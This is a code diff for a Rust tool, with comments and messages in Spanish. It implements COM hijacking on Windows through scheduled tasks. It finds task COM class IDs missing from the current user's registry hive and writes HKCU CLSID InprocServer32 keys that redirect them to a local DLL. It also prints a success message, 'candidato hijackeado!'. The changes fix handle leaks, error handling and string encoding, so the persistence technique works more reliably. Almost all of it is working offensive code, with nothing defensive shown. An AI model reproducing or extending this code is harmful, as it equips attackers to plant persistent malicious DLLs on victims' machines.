@@ -55,8 +55,9 @@ pub fn get_sched_com_candidates() -> Result<Vec<ComCandidate>, String> {
     }
 
     let path = rtl_format_current_user_key_path()?;
-    let hkcu_handle = nt_open_key(&path, KEY_READ, std::ptr::null_mut())?;
+    let hkcu_handle = nt_open_key(&path, KEY_READ, std::ptr::null_mut());
     let _ = rtl_free_self_process_heap(path.Buffer as LPVOID);
+    let hkcu_handle = hkcu_handle?;
     let mut candidates_v2: Vec<ComCandidate> = Vec::new();
 
     for candidate_v1 in &candidates_v1 {
@@ -68,7 +69,7 @@ pub fn get_sched_com_candidates() -> Result<Vec<ComCandidate>, String> {
                 let hkcu_subkey = format!("Software\\Classes\\CLSID\\{}", class_id);
                 unicode_string_dyn!(hkcu_unicode, hkcu_subkey);
 
-                let not_in_hkcu =
+                let not_in_hkcu = //creamos un var que contrendra el resultado bool que sera true si no existe en hcku
                     match nt_open_key(&hkcu_unicode, KEY_READ | KEY_WOW64_64KEY, hkcu_handle) {
                         Ok(key_handle) => {
                             let _ = nt_close(key_handle);
@@ -92,14 +93,23 @@ pub fn get_sched_com_candidates() -> Result<Vec<ComCandidate>, String> {
                     KEY_READ | KEY_WOW64_64KEY,
                     std::ptr::null_mut(),
                 ) {
-
-                    let dll_path = nt_query_value_key_string(key_handle, &UNICODE_STRING::default())?;
+                    let dll_path = match nt_query_value_key_string( //dll_path
+                        key_handle,
+                        &UNICODE_STRING::default(),
+                    ) {
+                        Ok(val) => val,
+                        Err(_) => {
+                            let _ = nt_close(key_handle);
+                            continue;
+                        }
+                    };
                     let threading_model_unicode = unicode_string!("ThreadingModel");
-                    let threading_model =
-                        nt_query_value_key_string(key_handle, &threading_model_unicode)?;
+                    let threading_model = //threading model
+                        nt_query_value_key_string(key_handle, &threading_model_unicode)
+                            .unwrap_or_default();
 
                     let _ = nt_close(key_handle);
-                    candidates_v2.push(ComCandidate {
+                    candidates_v2.push(ComCandidate { //guardamos candidato con el dll_path y el threading model ya completo
                         task: candidate_v1.clone(),
                         class_id: class_id.clone(),
                         dll_path,
@@ -169,6 +179,7 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
     let _ = nt_close(clsid_root_handle);
 
     if state == REG_OPENED_EXISTING_KEY {
+        let _ = nt_close(class_handle);
         return Err("[!] La clave ya existia, este error es raro y no debe de aparecer.".to_string());
     }
 
@@ -189,10 +200,17 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
     let _ = nt_close(class_handle);
     
 
-    let peb = Peb::new()?;
+    let peb = match Peb::new() {
+        Ok(peb) => peb,
+        Err(e) => {
+            let _ = nt_close(inproc_handle);
+            return Err(e.to_string());
+        }
+    };
     let current_directory = match unsafe { peb.current_directory() } {
         Some(response) => response,
         None => {
+            let _ = nt_close(inproc_handle);
             return Err(
                 "[!] No se ha podido encontrar la ruta del ejecutable recorriendo la PEB, este error es raro."
                     .to_string(),
@@ -200,7 +218,11 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
         }
     };
 
-    let dll_full_path = format!("{current_directory}{DLL_NAME}");
+    let dll_full_path = if current_directory.ends_with('\\') || current_directory.ends_with('/') {
+        format!("{current_directory}{DLL_NAME}")
+    } else {
+        format!("{current_directory}\\{DLL_NAME}")
+    };
     let dll_path_utf16: Vec<u8> = dll_full_path
         .encode_utf16()
         .chain(std::iter::once(0))
@@ -214,13 +236,22 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
         }
     };
 
-    let tipo_valor_threading_model = unicode_string!("ThreadingModel");
-    match nt_set_value_key(inproc_handle, &tipo_valor_threading_model , REG_SZ, candidate.threading_model.as_bytes()) { 
-        Err(e) => {
-            let _ = nt_close(inproc_handle);
-            return Err(e);
-        }
-    };
+    if !candidate.threading_model.is_empty() {
+        let tipo_valor_threading_model = unicode_string!("ThreadingModel");
+        let threading_model_utf16: Vec<u8> = candidate // la func espera utf16
+            .threading_model
+            .encode_utf16()
+            .chain(std::iter::once(0))
+            .flat_map(|c| c.to_le_bytes())
+            .collect();
+        match nt_set_value_key(inproc_handle, &tipo_valor_threading_model, REG_SZ, &threading_model_utf16) {
+            Ok(_) => { },
+            Err(e) => {
+                let _ = nt_close(inproc_handle);
+                return Err(e);
+            }
+        };
+    }
 
     let _ = nt_close(inproc_handle);
 
@@ -237,6 +268,16 @@ pub fn dinamic_com() -> Result<(), String> {
         "[+] Candidato elegido: {} ({})",
         chosen_candidate.task.name, chosen_candidate.class_id
     );
+
+    match create_hcku_registry_keys(chosen_candidate) {
+        Ok(_) => println!("[+] Claves en el registro creadas, candidato hijackeado!"),
+        Err(e) => {
+            return Err(format!(
+                "[!] Ha habido un error creando las claves del candidato a hijackear: {}.",
+                e
+            ));
+        }
+    }
 
     Ok(())
 }
